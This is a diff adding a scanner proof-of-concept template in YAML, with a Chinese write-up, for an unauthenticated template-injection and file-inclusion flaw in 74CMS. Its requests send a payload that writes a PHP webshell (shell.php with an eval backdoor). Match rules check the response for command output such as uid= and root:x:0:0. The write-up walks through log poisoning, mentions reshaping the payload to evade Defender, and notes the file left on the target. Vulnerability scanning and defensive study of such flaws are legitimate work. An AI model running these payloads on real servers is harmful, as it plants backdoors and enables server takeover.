@@ -1,0 +1,155 @@
+Id:
+VulnIde: 'vuln-Tss-0060-2'
+Name: '(环境搭建+复现)74CMS模版注入+文件包含getshell'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/74cms_Home_Setup_v6.0.20/upload/index.phpm=home&a=assign_resume_tpl'
+    PostData: |-
+      variable=1&tpl=<php fputs(fopen("shell.php","w"),"<php \$a=\$_POST['x'];\$b='a';eval(\$\$b);>")>; ob_flush();>/r/n<qscms/company_show
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: GET
+    Url: '/'
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】原文链接
+
+  0x00 简介
+
+  骑士 
+  CMS
+  人才招聘系统是基于PHP+MYSQL的免费网站管理系统源码,提供完善的人才招聘网站建设方案。
+
+  0x01 漏洞概述
+
+  骑士 CMS 官方发布安全更新，修复了一处远程代码执行漏洞。由于骑士 CMS
+
+  某些函数存在过滤不严格，攻击者通过构造恶意请求，配合文件包含漏洞可在无需登录的情况下执行任意代码，控制服务器。
+
+  0x02 影响版本
+
+  骑士 CMS 
+
+  0x03 环境搭建
+
+  1、下载最新版74cms。
+
+  https://www.74cms.com/download/index.html
+
+
+
+
+
+  2、使用phpstudy进行搭建。
+
+  进入upload目录即可进入安装程序。
+
+  0x04 漏洞利用
+
+  1、首先通过日志写入Payload。这么写payload因为测试环境我的Defender报毒了，就简单变形一下即可绕过。
+
+
+
+
+
+
+  POST /74cms_Home_Setup_v6.0.20/upload/index.phpm=home&a=assign_resume_tpl HTTP/1.1
+
+  variable=1&tpl=
+  ")>; ob_flush();>/r/n
+
+  2、包含日志。默认日志位置为data/Runtime/Logs/Home/Y_M_D.log
+
+
+
+
+
+
+  POST /74cms_Home_Setup_v6.0.20/upload/index.phpm=home&a=assign_resume_tpl HTTP/1.1
+
+  variable=1&tpl=data/Runtime/Logs/Home/20_12_16.log
+
+  3、此时根目录下就会生成shell.php文件。
+
+
+
+
+
+  4、连接即可。
+
+
+
+
+
+  0x05 修复方式
+
+  http://www.74cms.com/news/show-2497.html
+
+  从官方公布的信息来看，官方修复了两个地方：
+
+  1、/Application/Common/Controller/BaseController.class.php
+
+  左图修复前，右图为修复后。
+
+  parseTemplate对","src":"https://g.yuque.com/gr/latexview-%3EparseTemplate%E5%AF%B9"}">
+  tpl参数进行处理，并对处理结果$tpl_file进行is_file判断。后续主要判断传入的是否为文件。
+
+
+
+
+
+  2、/ThinkPHP/Library/Think/View.class.php
+
+  左图修复前，右图为修复后。
+
+  主要更改的是，新版本日志不再包含模板名称。也就无法写入payload。
+
+
+
+
+
+  0x06 Tips ：
+
+  payload ：
+
+
+  variable=1&tpl=
+  ")>;
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `shell.php`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-2067）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://www.74cms.com/news/show-2497.html'
+PocType: yaml
+PocNum: 2
+Hash: ""
